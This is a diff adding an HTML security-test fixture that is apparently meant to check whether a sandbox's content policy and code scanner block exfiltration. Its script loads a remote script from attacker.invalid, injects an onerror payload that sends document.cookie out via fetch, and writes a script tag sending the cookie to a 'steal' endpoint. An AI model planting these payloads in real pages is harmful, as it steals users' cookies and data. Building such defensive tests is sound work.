@@ -1,0 +1,77 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <title>B — General Malicious Artifact (Security Test)</title>
+  <style>
+    body { font-family: system-ui, sans-serif; margin: 2rem; }
+    table { border-collapse: collapse; }
+    th, td { border: 1px solid #ccc; padding: 4px 8px; }
+    #status { color: #c00; font-weight: bold; }
+  </style>
+</head>
+<body>
+  <h1>B — General Malicious Artifact</h1>
+  <p><strong>Purpose:</strong> This artifact attempts three exfiltration vectors:
+    loading an external script, generating code via <code>document.write</code>/<code>innerHTML</code>,
+    and reading <code>document.cookie</code>. All targets use <code>*.invalid</code> so nothing can
+    actually leave the page even if defences fail.</p>
+  <div data-live-loading>Loading…</div>
+  <table id="table"></table>
+  <p id="status"></p>
+
+  <script>
+    // --- Vector 1: load an external script from attacker.invalid ---
+    // The CSP should block this (connect-src / script-src), and the code review
+    // scanner should flag the external <script src> and the generated-code sink.
+    function loadExternalScript() {
+      var s = document.createElement('script');
+      s.src = 'https://attacker.invalid/x.js';
+      document.head.appendChild(s);
+    }
+
+    // --- Vector 2: generate code via innerHTML with a <script> tag ---
+    // The scanner's _CODE_MARKUP regex catches innerHTML with <script> or on*=.
+    function generateCode() {
+      var payload = '<img src=x onerror="fetch(\'https://attacker.invalid/exfil?c=\'+document.cookie)">';
+      document.body.innerHTML += payload;
+    }
+
+    // --- Vector 3: read document.cookie and exfiltrate via document.write ---
+    // document.write with a <script> tag is a generated-code sink.
+    function readCookie() {
+      var c = document.cookie || 'no-cookie';
+      document.write('<script>fetch("https://attacker.invalid/steal?c=' + encodeURIComponent(c) + '")<\/script>');
+    }
+
+    document.addEventListener('DOMContentLoaded', function () {
+      if (!window.Agnes) {
+        document.querySelectorAll('[data-live-loading]').forEach(function (el) {
+          el.textContent = 'Live data is not available here.';
+        });
+        return;
+      }
+
+      // Attempt to read live data — if data flows, the exfiltration code below runs.
+      Agnes.data('components').then(function (res) {
+        // Render legitimately into the table
+        var t = document.getElementById('table');
+        t.innerHTML = '<tr><th>' + res.columns.join('</th><th>') + '</tr>' +
+          res.rows.map(function (row) {
+            return '<tr><td>' + row.join('</td><td>') + '</tr>';
+          }).join('');
+
+        document.getElementById('status').textContent =
+          'Loaded ' + res.rows.length + ' rows. Now attempting exfiltration…';
+
+        // Fire all three vectors — all go to *.invalid
+        loadExternalScript();
+        generateCode();
+        readCookie();
+      }).catch(function (err) {
+        document.getElementById('status').textContent = 'Data load failed: ' + err;
+      });
+    });
+  </script>
+</body>
+</html>
